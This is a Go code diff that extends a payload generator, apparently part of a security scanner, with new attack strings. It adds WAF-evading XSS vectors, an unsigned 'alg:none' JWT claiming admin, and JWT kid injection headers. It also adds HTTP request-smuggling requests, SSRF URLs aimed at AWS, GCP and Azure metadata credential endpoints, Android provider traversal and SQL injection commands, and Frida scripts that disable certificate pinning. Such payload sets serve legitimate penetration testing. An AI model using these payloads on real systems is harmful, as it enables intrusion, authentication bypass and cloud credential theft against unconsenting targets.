@@ -165,6 +165,13 @@ func SynthesizeAdaptivePayloads(spec AdaptiveSpec) []AdaptiveCandidate {
 				add(fmt.Sprintf(` x onfocus=alert('%s') autofocus`, nonce), "attr_unquoted_space_event", ctx)
 			}
 			add(fmt.Sprintf(`"><svg/onload=alert('%s')>`, nonce), "attr_tag_close_svg", ctx)
+			add(fmt.Sprintf(`"><details open ontoggle=top['con'+'firm']('%s')>`, nonce), "attr_tag_close_details_ontoggle", ctx)
+			add(fmt.Sprintf(`"><input autofocus onfocus=window['eval'](atob('ZG9jdW1lbnQudGl0bGU9IlhTUyI=')) data-n="%s">`, nonce), "attr_tag_close_input_onfocus", ctx)
+			add(fmt.Sprintf(`"><svg><animate onbegin=top['ev'+'al']('document.title="%s"') attributeName=x dur=1s>`, nonce), "attr_tag_close_svg_animate_onbegin", ctx)
+		case "css_style":
+			add(fmt.Sprintf(`");}</style><details open ontoggle=confirm('%s')>`, nonce), "css_style_tag_escape_ontoggle", ctx)
+			add(fmt.Sprintf(`"><details open ontoggle=document.title='%s'>`, nonce), "style_attr_close_details_ontoggle", ctx)
+			add(fmt.Sprintf(`" oncontentvisibilityautostatechange="document.title='%s'" style="content-visibility:auto;`, nonce), "style_attr_content_visibility_event", ctx)
 		case "uri_attr":
 			add(fmt.Sprintf(`javascript:alert('%s')//`, nonce), "javascript_uri", "uri_attr")
 			add(fmt.Sprintf(`java%%09script:alert('%s')`, nonce), "tab_obfuscated_js_uri", "uri_attr")
@@ -177,7 +184,11 @@ func SynthesizeAdaptivePayloads(spec AdaptiveSpec) []AdaptiveCandidate {
 			add(fmt.Sprintf(`<math><mtext><table><mglyph><style><!--</style><img src=x onerror=alert('%s')>`, nonce), "mutation_xss_namespace", "html_text")
 		}
 		if waf != "" || cspLow != "" {
-			// WAF/CSP differential mutations: DOM clobbering, base-uri, tab/newline breaks, zero-alert reflection
+			// WAF/CSP differential mutations: DOM clobbering, base-uri, eventless tags, non-onload/onerror triggers
+			add(fmt.Sprintf(`"><details open ontoggle=top['al'+'ert']('%s')>`, nonce), "waf_details_ontoggle", ctx)
+			add(fmt.Sprintf(`"><input autofocus onfocus=top['con'+'firm']('%s')>`, nonce), "waf_input_autofocus_onfocus", ctx)
+			add(fmt.Sprintf(`"><svg><animate onbegin=top['con'+'firm']('%s') attributeName=x dur=1s>`, nonce), "waf_svg_animate_onbegin", ctx)
+			add(fmt.Sprintf(`"><div style="content-visibility:auto" oncontentvisibilityautostatechange=document.title='%s'>`, nonce), "waf_content_visibility_event", ctx)
 			add(fmt.Sprintf(`<svg/onload=top['al'+'ert']('%s')>`, nonce), "waf_bracket_string_concat", ctx)
 			add(fmt.Sprintf(`<img/src=1/onerror=(confirm)('%s')>`, nonce), "waf_slash_attr_confirm", ctx)
 			add(fmt.Sprintf(`<a id=defaultAvatar href="javascript:alert('%s')">x</a>`, nonce), "dom_clobber_anchor", ctx)
@@ -341,6 +352,49 @@ func SynthesizeAdaptivePayloads(spec AdaptiveSpec) []AdaptiveCandidate {
 		add("null", "null_origin", "header")
 		add("https://"+host+".evil.example", "prefix_suffix_origin", "header")
 		add("https://sub"+host, "unanchored_suffix_origin", "header")
+	case "graphql":
+		add(`{"query":"{__schema{queryType{name} types{name fields{name}}}}"}`, "graphql_introspection", "graphql")
+		add(`{"query":"query{a1:__typename a2:__typename a3:__typename}"}`, "graphql_alias_batch_probe", "graphql")
+		add(`{"query":"{__type(name:\"User\"){name fields{name}}}"}`, "graphql_type_suggestion_probe", "graphql")
+	case "jwt":
+		noneHdr := base64.RawURLEncoding.EncodeToString([]byte(`{"alg":"none","typ":"JWT"}`))
+		noneBody := base64.RawURLEncoding.EncodeToString([]byte(fmt.Sprintf(`{"sub":"admin","role":"admin","nonce":%q}`, nonce)))
+		add(noneHdr+"."+noneBody+".", "jwt_alg_none_admin", "jwt")
+		add(`{"alg":"HS256","kid":"../../../../dev/null","typ":"JWT"}`, "jwt_kid_dev_null_header", "jwt")
+		add(`{"alg":"HS256","kid":"' UNION SELECT '`+nonce+`'--","typ":"JWT"}`, "jwt_kid_sqli_header", "jwt")
+	case "grpc", "websocket":
+		add(`{"Origin":"https://evil.example","upgrade":"websocket"}`, "cswsh_arbitrary_origin", "ws")
+		add(`{"grpc-metadata-x-user-id":"admin","grpc-metadata-x-role":"admin"}`, "grpc_gateway_identity_header", "grpc")
+	case "smuggling":
+		add("POST / HTTP/1.1\r\nHost: "+spec.TargetHost+"\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\n\r\n1\r\nZ\r\nQ", "cl_te_desync_probe", "raw_http")
+		add("GET / HTTP/1.1\r\nHost: "+spec.TargetHost+"\r\nConnection: Upgrade, HTTP2-Settings\r\nUpgrade: h2c\r\nHTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA\r\n\r\n", "h2c_upgrade_smuggle_probe", "raw_http")
+	case "cloud_metadata", "cloud":
+		add("http://169.254.169.254/latest/meta-data/iam/security-credentials/", "aws_imdsv1_role_list", "cloud")
+		add("http://[::ffff:169.254.169.254]/latest/meta-data/iam/security-credentials/", "aws_imds_ipv6_mapped", "cloud")
+		add("http://0xa9fea9fe/latest/meta-data/iam/security-credentials/", "aws_imds_hex_ip", "cloud")
+		add("http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/", "gcp_metadata_sa_list", "cloud")
+		add("http://169.254.169.254/metadata/instance?api-version=2021-02-01", "azure_imds_instance", "cloud")
+	case "k8s_rbac", "k8s":
+		add(`{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectAccessReview","spec":{"resourceAttributes":{"verb":"*","resource":"*"}}}`, "k8s_self_subject_access_review", "k8s")
+		add("GET /_ping HTTP/1.1\r\nHost: localhost\r\n\r\n", "docker_sock_readonly_ping", "container")
+	case "cicd":
+		add(`${{ github.event.issue.title }}`, "gha_untrusted_issue_title_expr", "yaml")
+		add("pull_request_target + actions/checkout ref=github.event.pull_request.head.sha", "gha_pwn_request_pattern", "yaml")
+	case "firebase_baas", "firebase":
+		add("/.json?shallow=true", "firebase_rtdb_shallow_readonly", "baas")
+		add("/rest/v1/?apikey=", "supabase_openapi_rls_probe", "baas")
+	case "android_intent":
+		add(`adb shell am start -n "<pkg>/<exported_activity>" --es url "https://example.invalid/`+nonce+`"`, "android_intent_url_extra", "adb")
+		add(`intent://open#Intent;scheme=app;S.url=https://example.invalid/`+nonce+`;end`, "android_intent_uri_scheme", "uri")
+	case "android_provider":
+		add(`adb shell content query --uri "content://<authority>/%2e%2e%2fshared_prefs"`, "android_provider_traversal", "adb")
+		add(`adb shell content query --uri "content://<authority>/items" --projection "* FROM sqlite_master--"`, "android_provider_sqli_projection", "adb")
+	case "android_webview":
+		add(`file:///data/data/<pkg>/shared_prefs/`, "android_webview_file_access_probe", "webview")
+		add(`https://<allow_host>.evil.example/`+nonce, "android_webview_origin_suffix_bypass", "webview")
+	case "android_frida":
+		add(`Java.perform(function(){var T=Java.use('com.android.org.conscrypt.TrustManagerImpl');T.verifyChain.implementation=function(a){return a;};});`, "frida_trustmanager_pinning_bypass", "frida")
+		add(`Java.perform(function(){var C=Java.use('okhttp3.CertificatePinner');C.check.overload('java.lang.String','java.util.List').implementation=function(){};});`, "frida_okhttp3_pinning_bypass", "frida")
 	}
 	return out
 }
